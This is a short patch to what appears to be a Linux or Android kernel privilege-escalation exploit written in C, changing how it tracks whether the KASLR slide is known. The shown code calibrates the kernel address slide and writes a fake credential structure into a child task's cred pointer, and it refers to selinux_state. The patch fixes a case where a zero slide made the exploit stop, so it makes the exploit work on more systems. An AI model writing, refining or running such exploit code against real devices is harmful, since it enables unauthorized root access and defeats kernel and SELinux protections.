@@ -1941,7 +1941,7 @@ static unsigned long long calibrate_base(unsigned char *raw)
         unsigned long long site0 = 0;
 
         c = scan_timer_allocs(raw, (size_t)n, me, ptrs, 512, &site0);
-        if (c > 0 && site0 && STATIC_TIMER_SITE && !g_slide)
+        if (c > 0 && site0 && STATIC_TIMER_SITE && !g_slide_known)
         {
             unsigned long long sl = site0 - STATIC_TIMER_SITE;
 
@@ -7586,7 +7586,10 @@ int main(int argc, char **argv)
         if (stage_write(g_child_task + OFF_TASK_CRED, 2, "fake_cred",
                         raw, &fc, NULL, NULL))
             park_forever("fake cred write failed");
-        if (!g_slide)
+        /* A slide of 0 is a valid boot (KASLR offset 0 on a 2 MiB-aligned
+         * load, e.g. issue #86): the value alone cannot say whether it is
+         * known, so gate on the flag the plant sets with it. */
+        if (!g_slide_known)
             park_forever("no KASLR slide");
         fake_cred_a = fc.A;
         logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
@@ -7786,6 +7789,7 @@ int main(int argc, char **argv)
             memset(&pc, 0, sizeof pc);
             pc.kptr_restrict = g_kptr_restrict;
             pc.slide = g_slide;
+            pc.slide_known = g_slide_known;
             pc.log = timer_guard_log;
             prim.ctx = raw;
             prim.write_zero = timer_guard_write_zero;
